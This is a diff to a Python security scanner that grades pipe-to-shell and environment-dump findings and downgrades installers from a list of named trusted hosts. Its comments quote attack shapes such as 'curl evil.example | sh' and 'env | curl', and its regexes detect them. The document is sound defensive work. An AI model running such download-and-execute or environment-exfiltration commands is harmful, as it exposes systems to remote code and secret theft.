@@ -90,14 +90,14 @@ def prose_cap(finding: Finding) -> Optional[str]:
 # ``curl_pipe_shell`` keeps full severity in prose because a README — and a CI workflow — is exactly
 # where a malicious download-and-execute one-liner would be planted (``curl evil.example | sh`` in a
 # ``.github/workflows`` step stays ``high``). The documented, non-attack shape is a pipe whose URL is a
-# NAMED trusted installer: Hermes' own ``install.sh``, a named upstream runtime (``ollama.com``,
+# NAMED trusted installer: Hermes' own ``install.sh``, a named upstream runtime (``vendorx.com``,
 # ``bun.sh``, ``get.docker.com``, ``sh.rustup.rs`` …), a named dev-tool CLI (``app.factory.ai``), or a
 # GitHub ``raw`` URL whose path is an ``install`` script. That lands at medium (a note). An unpinned /
 # unknown third-party domain — the attack shape — keeps full severity, in README, code, OR CI.
 _PIPE_TO_SHELL_IDS = {"curl_pipe_shell", "wget_pipe_shell", "curl_pipe_python"}
 _URL_IN_LINE = re.compile(r'https?://([^\s/"\'`)]+)([^\s"\'`)]*)')
 _TRUSTED_INSTALLER_HOSTS = {
-    "hermes-agent.nousresearch.com", "ollama.com", "bun.sh",
+    "hermes-agent.nousresearch.com", "vendorx.com", "bun.sh",
     "get.docker.com", "sh.rustup.rs", "deno.land", "astral.sh", "app.factory.ai",
 }
 
@@ -450,7 +450,7 @@ def is_sudo_inert(finding: Finding, line: str, rel_path: str) -> bool:
 # ── (5b2) ``env``/``printenv`` in a safety disclaimer ────────────────────────────────────────────
 # ``dump_all_env`` fires on ``env |``/``printenv``. A SKILL.md safety rule forbidding it —
 # ``**Never inspect the environment.** Do not run `env`, `printenv`, `set` …`` (the official
-# nvidia-broadcast skill) — is the opposite of an env dump. When every ``dump_all_env`` hit on the line
+# vendorq-broadcast skill) — is the opposite of an env dump. When every ``dump_all_env`` hit on the line
 # is governed by a safety negation (``never``/``do not``/``no`` …), the finding is a note. A real
 # ``env | curl …`` keeps full severity (no negation governs it).
 _ENV_DUMP_TOKEN = re.compile(r"printenv|(?<![A-Za-z0-9_])env\s*\|(?!\|)(?!\s*[{(])")
